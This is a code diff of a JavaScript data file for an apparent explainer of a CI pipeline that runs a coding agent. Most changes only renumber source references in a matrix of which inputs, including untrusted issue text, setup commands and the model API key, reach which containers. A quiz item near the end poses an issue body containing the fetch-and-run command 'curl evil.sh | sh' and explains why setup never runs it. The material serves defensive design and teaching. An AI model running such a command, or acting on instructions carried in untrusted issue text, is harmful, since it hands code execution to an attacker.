@@ -176,7 +176,7 @@ const MATRIX = {
       what: "Issue text",
       cells: [
         ["✓", "reads it and builds the brief", [`${WFI}:911-912`]],
-        ["✓", "inside the brief file", [`${WFI}:1128`]],
+        ["✓", "inside the brief file", [`${WFI}:1130`]],
         ["✕", "the brief is copied in only after setup's container is gone", [`${S}:900-949`]],
         [
           "✓",
@@ -189,7 +189,7 @@ const MATRIX = {
       what: "Verified plan",
       cells: [
         ["✓", "the trusted author's current Verified plan", [`${WFI}:876-899`]],
-        ["✓", "--input", [`${WFI}:1129`]],
+        ["✓", "--input", [`${WFI}:1131`]],
         ["✕", "copied in only after setup's container is gone", [`${S}:900-949`]],
         ["✓", "/agent-kit/in/verified-plan.md", [`${S}:946`]],
       ],
@@ -197,8 +197,8 @@ const MATRIX = {
     {
       what: "The Caller's setup_commands",
       cells: [
-        ["✓", "from the Caller's workflow, written to a file", [`${WFI}:1132-1136`]],
-        ["✓", "--setup-commands", [`${WFI}:1135`]],
+        ["✓", "from the Caller's workflow, written to a file", [`${WFI}:1134-1138`]],
+        ["✓", "--setup-commands", [`${WFI}:1137`]],
         ["✓", "/agent-kit/setup/setup.sh", [`${SB}:155-166`]],
         [
           "✕",
@@ -210,7 +210,7 @@ const MATRIX = {
     {
       what: "The checkout's files",
       cells: [
-        ["✓", "detached at the base", [`${WFI}:1118-1120`]],
+        ["✓", "detached at the base", [`${WFI}:1120-1122`]],
         ["✓", "workspace.tar + base.pack", [`${S}:498-539`]],
         ["✓", "copied in before setup runs", [`${S}:810-817`]],
         ["✓", "restored after the archive", [`${S}:838-844`]],
@@ -219,7 +219,7 @@ const MATRIX = {
     {
       what: "Model API key",
       cells: [
-        ["✓", "the launch step's environment alone", [`${WFI}:1082-1090`]],
+        ["✓", "the launch step's environment alone", [`${WFI}:1084-1092`]],
         [
           "✓",
           "in the model proxy only; removed from every command",
@@ -251,14 +251,14 @@ export const DATA = {
       label: "GitHub & the trusted jobs",
       role: "runner · job token",
       kind: "host",
-      refs: [`${WFI}:824-846`, `${WFI}:1175-1205`, `${PIR}:7-8`],
+      refs: [`${WFI}:824-846`, `${WFI}:1177-1207`, `${PIR}:7-8`],
     },
     {
       id: "launcher",
       label: "Launcher",
       role: "on the launch job's runner",
       kind: "host",
-      refs: [`${S}:750-758`, `${SB}:188-214`, `${WFI}:1080-1161`],
+      refs: [`${S}:750-758`, `${SB}:188-214`, `${WFI}:1082-1163`],
     },
     {
       id: "setup",
@@ -404,7 +404,7 @@ export const DATA = {
             { zone: "launcher", key: "credential", value: "this step's env only" },
             { zone: "launcher", key: "commit", value: "workspace.tar + base.pack" },
           ],
-          refs: [`${WFI}:1080-1161`, `${WFI}:1127-1136`, `${S}:471-472`, `${S}:630-639`],
+          refs: [`${WFI}:1082-1163`, `${WFI}:1129-1138`, `${S}:471-472`, `${S}:630-639`],
           detail: {
             shape:
               "git checkout --detach $BASE_SHA\nagent-kit stage implement\n  --harness claude-code --model <model> --trusted-ref $GITHUB_SHA\n  --brief implement-brief.md --input verified-plan.md\n  --result implement.json --bundle branch.bundle\n  --setup-commands setup-commands.sh\n  --setup-registries registry.npmjs.org\n  --setup-paths /root/.cache/ms-playwright\n  [--sandbox-image <image>] [--proving-run]",
@@ -833,7 +833,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           msg: "artifact",
           caption: "Hand both files to the next job as an artifact; nothing pushed yet.",
           delta: [{ zone: "github", key: "launch", value: "done: artifact" }],
-          refs: [`${S}:1132-1146`, `${WFI}:1163-1173`],
+          refs: [`${S}:1132-1146`, `${WFI}:1165-1175`],
           detail: {
             shape:
               "agent-kit-implement-stage:\n  implement-stage/implement.json\n  implement-stage/branch.bundle",
@@ -847,9 +847,9 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           delta: [{ zone: "github", key: "publish", value: "done: draft PR open" }],
           refs: [
             `${WFI}:3-9`,
-            `${WFI}:1175-1205`,
-            `${WFI}:1362-1371`,
-            `${WFI}:1518-1533`,
+            `${WFI}:1177-1207`,
+            `${WFI}:1364-1373`,
+            `${WFI}:1522-1537`,
             `${PUB}:1-8`,
           ],
           detail: {
@@ -868,7 +868,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       question: "The issue body says curl evil.sh | sh. Does the setup container run it?",
       choices: ["Yes, setup runs what the issue asks", "Only if it is in the plan", "No"],
       correct: 2,
-      why: "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:99, .github/workflows/agent-implement-reusable.yml:1132-1136, cli/src/stage.mjs:900-949).",
+      why: "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:99, .github/workflows/agent-implement-reusable.yml:1134-1138, cli/src/stage.mjs:900-949).",
     },
     {
       id: "cp-global",
@@ -906,7 +906,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       title: "The launch job",
       shape:
         "ubuntu-latest; permissions: contents: read, issues: read, packages: read\nreads GitHub, writes nothing to it\nbuilds the brief, runs the Launcher, uploads an artifact",
-      refs: [`${WFI}:824-846`, `${WFI}:901-961`, `${WFI}:1163-1173`],
+      refs: [`${WFI}:824-846`, `${WFI}:901-961`, `${WFI}:1165-1175`],
     },
     "github:publish": {
       title: "Publish, verify, draft PR",
@@ -914,9 +914,9 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
         "publish   validates the result and the bundle as data, then pushes the branch\nverify    runs setup_commands and verify_commands on the branch, no write credential\ndraft-pr  opens the draft pull request\nno agent runs in any of these jobs",
       refs: [
         `${WFI}:3-9`,
-        `${WFI}:1175-1205`,
-        `${WFI}:1362-1371`,
-        `${WFI}:1518-1533`,
+        `${WFI}:1177-1207`,
+        `${WFI}:1364-1373`,
+        `${WFI}:1522-1537`,
         `${PUB}:1-8`,
       ],
     },
@@ -924,13 +924,13 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       title: "What the launch job hands the Launcher",
       shape:
         "--brief implement-brief.md        the issue text inside <untrusted_issue_context>\n--input verified-plan.md\n--setup-commands setup-commands.sh the Caller's setup_commands, as a file\n--setup-registries · --setup-paths · --sandbox-image\n--trusted-ref $GITHUB_SHA · --harness · --model\n--result · --bundle                where the two files go",
-      refs: [`${WFI}:1127-1138`],
+      refs: [`${WFI}:1129-1140`],
     },
     "launcher:credential": {
       title: "The model key",
       shape:
         "set in the launch step's environment alone\nremoved from every command the Launcher runs\nheld in the model proxy; never in a container",
-      refs: [`${WFI}:1082-1090`, `${S}:483-487`, `${S}:915-935`],
+      refs: [`${WFI}:1084-1092`, `${S}:483-487`, `${S}:915-935`],
     },
     "launcher:proxy": {
       title: "The model proxy",
